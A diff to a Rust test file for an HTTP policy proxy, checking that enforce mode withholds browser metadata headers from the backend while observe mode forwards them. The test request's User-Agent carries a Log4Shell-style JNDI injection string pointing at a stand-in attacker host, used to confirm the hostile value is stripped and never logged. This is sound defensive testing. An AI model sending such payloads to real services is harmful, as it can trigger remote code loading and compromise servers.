@@ -790,8 +790,31 @@ async fn compiled_policy_accepts_requests_relayed_by_a_reverse_proxy() {
     assert_eq!(request["reason"], "allowed");
 }
 
+/// A Chromium fetch() POST from a same-origin SPA, relayed by Caddy (#24).
+fn browser_post() -> String {
+    let body = r#"{"name":"a","quantity":1}"#;
+    format!(
+        "POST /api/items HTTP/1.1\r\nHost: app.example\r\nContent-Type: application/json\r\nContent-Length: {}\r\nAccept: application/json, text/plain, */*\r\nAccept-Encoding: gzip, deflate, br, zstd\r\nAccept-Language: de-DE,de;q=0.9,en;q=0.8\r\nAuthorization: Bearer token\r\nOrigin: https://app.example\r\nReferer: https://app.example/plan?week=51\r\nPriority: u=1, i\r\nSec-Ch-Ua: \"Chromium\";v=\"131\", \"Not_A Brand\";v=\"24\"\r\nSec-Ch-Ua-Mobile: ?0\r\nSec-Ch-Ua-Platform: \"Windows\"\r\nSec-Fetch-Dest: empty\r\nSec-Fetch-Mode: cors\r\nSec-Fetch-Site: same-origin\r\nUser-Agent: Mozilla/5.0 ${{jndi:ldap://attacker.example/a}}\r\nVia: 1.1 Caddy\r\nX-Forwarded-For: 192.0.2.1\r\n\r\n{body}",
+        body.len()
+    )
+}
+
+/// In BROWSER_METADATA order, which is the order events report them in.
+const BROWSER_METADATA_SENT: [&str; 10] = [
+    "user-agent",
+    "accept-language",
+    "referer",
+    "priority",
+    "sec-fetch-site",
+    "sec-fetch-mode",
+    "sec-fetch-dest",
+    "sec-ch-ua",
+    "sec-ch-ua-mobile",
+    "sec-ch-ua-platform",
+];
+
 #[tokio::test]
-async fn compiled_policy_accepts_browser_requests_and_passes_their_metadata() {
+async fn enforce_admits_browser_requests_but_withholds_their_metadata() {
     let backend = Backend::start().await;
     let proxy = Running::start_with(
         compiled_example(),
@@ -800,27 +823,69 @@ async fn compiled_policy_accepts_browser_requests_and_passes_their_metadata() {
         Limits::default(),
     )
     .await;
-    // A Chromium fetch() POST from a same-origin SPA, relayed by Caddy (#24).
-    let body = r#"{"name":"a","quantity":1}"#;
-    let browser = format!(
-        "POST /api/items HTTP/1.1\r\nHost: app.example\r\nContent-Type: application/json\r\nContent-Length: {}\r\nAccept: application/json, text/plain, */*\r\nAccept-Encoding: gzip, deflate, br, zstd\r\nAccept-Language: de-DE,de;q=0.9,en;q=0.8\r\nAuthorization: Bearer token\r\nOrigin: https://app.example\r\nReferer: https://app.example/plan?week=51\r\nPriority: u=1, i\r\nSec-Ch-Ua: \"Chromium\";v=\"131\", \"Not_A Brand\";v=\"24\"\r\nSec-Ch-Ua-Mobile: ?0\r\nSec-Ch-Ua-Platform: \"Windows\"\r\nSec-Fetch-Dest: empty\r\nSec-Fetch-Mode: cors\r\nSec-Fetch-Site: same-origin\r\nUser-Agent: Mozilla/5.0\r\nVia: 1.1 Caddy\r\nX-Forwarded-For: 192.0.2.1\r\n\r\n{body}",
-        body.len()
+    assert_status(
+        &exchange(proxy.address, browser_post().as_bytes()).await,
+        200,
     );
-    assert_status(&exchange(proxy.address, browser.as_bytes()).await, 200);
     {
         let requests = backend.requests.lock().unwrap();
         let seen = &requests[0].headers;
+        // Kept: authentication, CORS and content negotiation.
         assert_eq!(seen["origin"], "https://app.example");
-        assert_eq!(seen["referer"], "https://app.example/plan?week=51");
-        assert_eq!(seen["sec-fetch-site"], "same-origin");
+        assert_eq!(seen["authorization"], "Bearer token");
+        assert_eq!(seen["accept-encoding"], "gzip, deflate, br, zstd");
+        // Withheld: unvalidated client metadata, including a hostile User-Agent.
+        for name in BROWSER_METADATA_SENT {
+            assert!(!seen.contains_key(name), "{name} reached the backend");
+        }
         assert!(!seen.contains_key("x-forwarded-for"));
     }
     let undeclared = b"GET /api/health HTTP/1.1\r\nHost: app.example\r\nX-Requested-With: XMLHttpRequest\r\n\r\n";
     assert_status(&exchange(proxy.address, undeclared).await, 400);
     let events = proxy.stop().await;
     assert_eq!(backend.accepted(), 1);
+    let request = events.iter().find(|e| e["kind"] == "request").unwrap();
+    assert_eq!(request["decision"], "allow");
+    assert_eq!(request["metadata_headers"], json!(BROWSER_METADATA_SENT));
+    let blocked = events
+        .iter()
+        .filter(|e| e["kind"] == "request")
+        .nth(1)
+        .unwrap();
+    assert!(blocked.get("metadata_headers").is_none());
     let serialized = serde_json::to_string(&events).unwrap();
-    for secret in ["week=51", "de-DE", "Bearer"] {
+    for secret in ["week=51", "de-DE", "Bearer", "jndi", "Mozilla"] {
+        assert!(!serialized.contains(secret), "{secret}");
+    }
+}
+
+#[tokio::test]
+async fn observe_forwards_browser_metadata_unchanged_and_reports_it() {
+    let backend = Backend::start().await;
+    let proxy = Running::start_with(
+        compiled_example(),
+        backend.address,
+        Mode::Observe,
+        Limits::default(),
+    )
+    .await;
+    assert_status(
+        &exchange(proxy.address, browser_post().as_bytes()).await,
+        200,
+    );
+    {
+        let requests = backend.requests.lock().unwrap();
+        let seen = &requests[0].headers;
+        assert_eq!(seen["referer"], "https://app.example/plan?week=51");
+        assert_eq!(seen["sec-fetch-site"], "same-origin");
+        assert_eq!(seen["accept-language"], "de-DE,de;q=0.9,en;q=0.8");
+    }
+    let events = proxy.stop().await;
+    let request = events.iter().find(|e| e["kind"] == "request").unwrap();
+    assert_eq!(request["decision"], "allow");
+    assert_eq!(request["metadata_headers"], json!(BROWSER_METADATA_SENT));
+    let serialized = serde_json::to_string(&events).unwrap();
+    for secret in ["week=51", "de-DE", "jndi", "Mozilla"] {
         assert!(!serialized.contains(secret), "{secret}");
     }
 }
